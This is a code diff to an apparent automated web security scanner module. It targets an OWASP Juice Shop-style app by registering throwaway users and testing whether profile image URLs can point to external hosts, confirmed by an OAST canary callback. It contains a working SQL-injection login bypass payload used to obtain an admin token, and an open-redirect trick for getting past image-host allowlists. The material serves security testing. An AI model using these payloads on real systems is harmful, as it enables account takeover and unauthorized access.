@@ -227,84 +227,182 @@ def _post_field(ctx, url, field, value, headers):
     return last
 
 
+def _fresh_user_headers(ctx, base: str) -> tuple[dict, str | None]:
+    """Register+login a throwaway user; return (headers, token).
+
+    Profile-mutating probes (image URL, username) should run on an account
+    we own outright: mutating the hunt session or an admin account makes
+    modules clobber each other's state (imaging vs CSP-bypass both rewrite
+    the profile image) and pollutes a real account. Headers carry BOTH
+    Bearer and the `token` cookie — server-rendered profile pages commonly
+    authenticate by cookie only, so Bearer-only reads land on a login page
+    or a different user's profile.
+    """
+    import secrets as _secrets
+    tag = _secrets.token_hex(4)
+    email = f"zdprof{tag}@example.invalid"
+    password = "Zd-Passw0rd-123"
+    r = ctx.client.post(base + "/api/Users", json={
+        "email": email, "password": password, "passwordRepeat": password,
+        "username": f"zdprof{tag}", "securityQuestion": {"id": 1},
+        "securityAnswer": tag})
+    if r is None or r.status_code not in (200, 201):
+        r = ctx.client.post(base + "/rest/user/register", json={
+            "email": email, "password": password,
+            "passwordRepeat": password, "username": f"zdprof{tag}",
+            "securityQuestion": {"id": 1}, "securityAnswer": tag})
+        if r is None or r.status_code not in (200, 201):
+            return {}, None
+    lr = ctx.client.post(base + "/rest/user/login",
+                         json={"email": email, "password": password})
+    data = _json(lr) if lr is not None else None
+    token = ((data or {}).get("authentication") or {}).get("token") \
+        if isinstance(data, dict) else None
+    if not token:
+        return {}, None
+    return {"Authorization": f"Bearer {token}",
+            "Cookie": f"token={token}"}, token
+
+
+def _profile_auth(ctx, base: str) -> tuple[dict, str | None]:
+    """Auth for profile probes: fresh user first, then hunt session, then
+    the classic SQLi admin login as a last resort."""
+    headers, token = _fresh_user_headers(ctx, base)
+    if headers:
+        return headers, token
+    sess = getattr(ctx, "session", None)
+    if sess is not None and getattr(sess, "authenticated", False):
+        token = getattr(sess, "jwt", None)
+        headers = dict(sess.auth_headers)
+        if token:
+            headers["Cookie"] = f"token={token}"
+        return headers, token
+    r = ctx.client.post(base + "/rest/user/login",
+                        json={"email": "admin@juice-sh.op'--",
+                              "password": "x"})
+    authn = _json(r) if r is not None else None
+    token = ((authn or {}).get("authentication") or {}).get("token") \
+        if isinstance(authn, dict) else None
+    if not token:
+        return {}, None
+    return {"Authorization": f"Bearer {token}",
+            "Cookie": f"token={token}"}, token
+
+
 @register
 class CrossSiteImaging(AttackModule):
     name = "cross_site_imaging"
-    description = ("Profile images accept URLs — point one across the "
-                   "boundary (through the app's own open redirect when the "
-                   "direct hotlink is blocked) and the app serves a "
-                   "third-party image as its own content.")
+    description = ("Profile images accept URLs — point one at an external "
+                   "host we control (OAST canary, direct or through the "
+                   "app's own open redirect) and confirm the fetch by "
+                   "callback; stored-but-unfetched is only a lead.")
     category = "security-misconfiguration"
     owasp = ["A05"]
     default_severity = "low"
 
     def run(self, ctx: AttackContext) -> list[Finding]:
         base = _base(ctx.client)
-        sess = getattr(ctx, "session", None)
-        headers = dict(sess.auth_headers) if sess and sess.authenticated else {}
+        headers, token = _profile_auth(ctx, base)
         if not headers:
-            r = ctx.client.post(base + "/rest/user/login",
-                                json={"email": "admin@juice-sh.op'--",
-                                      "password": "x"})
-            authn = _json(r) if r is not None else None
-            token = ((authn or {}).get("authentication") or {}).get("token") \
-                if isinstance(authn, dict) else None
-            if not token:
-                return []
-            headers = {"Authorization": f"Bearer {token}"}
-        # Redirect-wrapped first: bypassing the image-host allowlist via the
-        # app's own redirect is the vulnerability; a direct external URL the
-        # allowlist happens to permit proves less.
-        candidates = [
+            return []
+        # Negative control: a benign same-origin image URL. Whatever the
+        # endpoint does with this is baseline behaviour, not imaging.
+        _post_field(ctx, base + "/profile/image/url", "imageUrl",
+                    "/assets/public/images/uploads/default.svg", headers)
+        # Candidate external image URLs, strongest proof first: our own
+        # OAST canary (callback = the profile render fetched across the
+        # boundary), redirect-wrapped to defeat host allowlists, then a
+        # public external image for apps that block loopback canaries.
+        oast = getattr(ctx, "oast", None)
+        oast_token = oast_url = None
+        candidates: list[str] = []
+        if oast is not None:
+            try:
+                oast_token, oast_url = oast.new_probe("cross-site-imaging")
+            except Exception:
+                oast_token = oast_url = None
+        if oast_url:
+            candidates += [f"/redirect?to={oast_url}", oast_url,
+                           "//" + oast_url.split("://", 1)[-1]]
+        candidates += [
             "/redirect?to=https://cataas.com/cat",
             "//cataas.com/cat",
             "https://cataas.com/cat",
         ]
-        accepted = None
         for url in candidates:
             r = _post_field(ctx, base + "/profile/image/url",
                             "imageUrl", url, headers)
             if r is None or not (200 <= r.status_code < 300):
                 continue
-            accepted = (url, r)
             # Verify storage: the profile must now serve this image URL.
+            readback = None
             for read in ("/profile", "/rest/user/whoami"):
                 got = ctx.client.get(base + read, headers=headers)
-                if got is not None and ("cataas.com" in (got.text or "")
-                                        or url in (got.text or "")):
+                if got is not None and url in (got.text or ""):
+                    readback = (read, got)
+                    break
+            if readback is None:
+                continue
+            read, got = readback
+            # Trigger a render so a browser/server fetches the image:
+            # profile page over HTTP, plus a real browser visit when
+            # available (the fetch is client-side in most SPAs).
+            ctx.client.get(base + "/profile", headers=headers)
+            browser = getattr(ctx, "browser", None)
+            if browser is not None:
+                from .browser import _browser_goto, browser_authenticate
+                browser_authenticate(browser, base, token)
+                _browser_goto(browser, base + "/profile")
+                _browser_goto(browser, base + "/#/profile")
+            # Confirmed ONLY on a token-matched callback fetch.
+            if oast is not None and oast_token and oast_url in url:
+                cb = None
+                try:
+                    cb = oast.wait_for(oast_token, timeout=3.0)
+                except Exception:
+                    cb = None
+                if cb is not None:
                     return [Finding(
-                        title=f"Cross-site imaging: external image hotlinked into profile ({url[:40]})",
+                        title="Cross-site imaging — external canary image fetched by profile render (callback hit)",
                         severity="low", category="security-misconfiguration",
                         endpoint=base + "/profile/image/url",
                         description=(
-                            f"The profile image accepted {url[:60]} and "
-                            f"`{read}` now serves the third-party image as "
-                            "the application's own content — tracking "
-                            "pixels, content spoofing, and image-based "
-                            "attacks follow."),
+                            f"The profile image accepted the external URL "
+                            f"{url[:80]}, `{read}` serves it as the profile "
+                            "image, and rendering the profile fetched our "
+                            "OAST canary (token-matched callback) — the app "
+                            "embeds third-party images as its own content: "
+                            "tracking pixels and content spoofing follow."),
                         remediation="Allowlist image hosts or proxy-and-cache external images.",
                         evidence=Evidence(method="POST",
                                           url=base + "/profile/image/url",
                                           status=r.status_code,
                                           request_body=json.dumps({"imageUrl": url}),
                                           response_headers=dict(r.headers),
-                                          response_body=(got.text or "")[:300]),
+                                          response_body=(
+                                              f"callback hit: {cb.method} "
+                                              f"{cb.path} from {cb.source}")),
                         confidence="confirmed",
-                        tags=["cross-site-imaging", "hotlink", "a05"])]
-        if accepted is not None:
-            url, r = accepted
+                        tags=["cross-site-imaging", "hotlink", "oast",
+                              "a05"])]
+            # Stored external URL but no observed fetch: lead, not proof.
             return [Finding(
-                title="Cross-site imaging: external image URL accepted (storage unverified)",
+                title="Cross-site imaging: external image URL stored in profile (fetch unverified)",
                 severity="low", category="security-misconfiguration",
                 endpoint=base + "/profile/image/url",
-                description=(f"The profile image endpoint accepted {url[:60]} "
-                             "but the stored value could not be read back."),
+                description=(
+                    f"The profile image accepted {url[:80]} and `{read}` "
+                    "now serves the third-party image URL as the profile "
+                    "image. No canary callback was observed (no OAST/"
+                    "browser render fetch), so cross-site fetching is "
+                    "unverified."),
                 remediation="Allowlist image hosts or proxy-and-cache external images.",
-                evidence=Evidence(method="POST", url=base + "/profile/image/url",
+                evidence=Evidence(method="POST",
+                                  url=base + "/profile/image/url",
                                   status=r.status_code,
                                   request_body=json.dumps({"imageUrl": url}),
                                   response_headers=dict(r.headers),
-                                  response_body=(r.text or "")[:300]),
+                                  response_body=(got.text or "")[:300]),
                 confidence="suspected",
                 tags=["cross-site-imaging", "hotlink", "a05"])]
         return []
